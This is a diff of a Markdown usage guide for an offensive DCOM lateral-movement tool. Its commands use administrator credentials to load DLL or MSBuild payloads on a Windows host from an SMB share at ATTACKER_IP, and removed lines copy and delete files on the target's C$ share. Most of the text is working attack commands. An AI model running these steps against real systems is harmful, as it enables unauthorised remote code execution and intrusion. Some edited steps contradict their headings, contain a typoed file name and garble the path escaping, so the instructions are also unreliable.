@@ -209,13 +209,7 @@ sudo smbserver.py share /path/to/payloads -username guest -password guest -smb2s
 **Step 2: Execute via DCOM**
 
 ```bash
-python3 dcom_loader_working.py 192.168.1.10 \
-    -d CORP \
-    -u administrator \
-    -p 'P@ssw0rd' \
-    -a payload.dll \
-    -m installutil \
-    -s '\\ATTACKER_IP\share\'
+python3 dcom_loader_working.py 192.168.1.10 -d CORP -u administrator -p 'P@ssw0rd' -a payload.dll -m installutil -s '\\\\ATTACKER_IP\\share\\load.dll'
 ```
 
 **What happens:**
@@ -240,12 +234,7 @@ python3 dcom_loader_working.py 192.168.1.10 \
 - SMB access to target C$ share (need local admin)
 
 ```bash
-python3 dcom_loader_working.py 192.168.1.10 \
-    -d CORP \
-    -u administrator \
-    -p 'P@ssw0rd' \
-    -a payload.dll \
-    -m installutil
+python3 dcom_loader_working.py 192.168.1.10 -d CORP -u administrator -p 'P@ssw0rd' -a load.dll -m installutil
 ```
 
 **What happens:**
@@ -266,18 +255,13 @@ python3 dcom_loader_working.py 192.168.1.10 \
 **Step 1: Start SMB Server**
 
 ```bash
-sudo python3 smbserver.py share /path/to/payloads -smb2support
+sudo smbserver.py share /path/to/payloads -smb2support
 ```
 
 **Step 2: Execute via DCOM**
 
 ```bash
-python3 dcom_loader_working.py 192.168.1.10 \
-    -d CORP \
-    -u administrator \
-    -p 'P@ssw0rd' \
-    -c 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe \\ATTACKER_IP\share\payload_msbuild.csproj' \
-    -m mmc
+python3 dcom_loader_working.py 192.168.1.10 -d CORP -u administrator -p 'P@ssw0rd' -a msbuild.csproj -m msbuild  -s "\\\\attack_ip\\share\\msbuild.csproj"
 ```
 
 **What happens:**
@@ -298,18 +282,10 @@ python3 dcom_loader_working.py 192.168.1.10 \
 
 ```bash
 # First, copy the csproj file via SMB
-smbclient //192.168.1.10/C$ -U 'CORP\administrator%P@ssw0rd' -c 'put payload_msbuild.csproj Windows\Temp\build.csproj'
+sudo smbserver.py share /path/to/payloads -smb2support
 
 # Execute via DCOM
-python3 dcom_loader_working.py 192.168.1.10 \
-    -d CORP \
-    -u administrator \
-    -p 'P@ssw0rd' \
-    -c 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe C:\Windows\Temp\build.csproj' \
-    -m mmc
-
-# Cleanup
-smbclient //192.168.1.10/C$ -U 'CORP\administrator%P@ssw0rd' -c 'del Windows\Temp\build.csproj'
+python3 dcom_loader_working.py 192.168.1.10 -d CORP -u administrator -p 'P@ssw0rd' -a msbuid.csproj -m msbuild
 ```
 
 ---
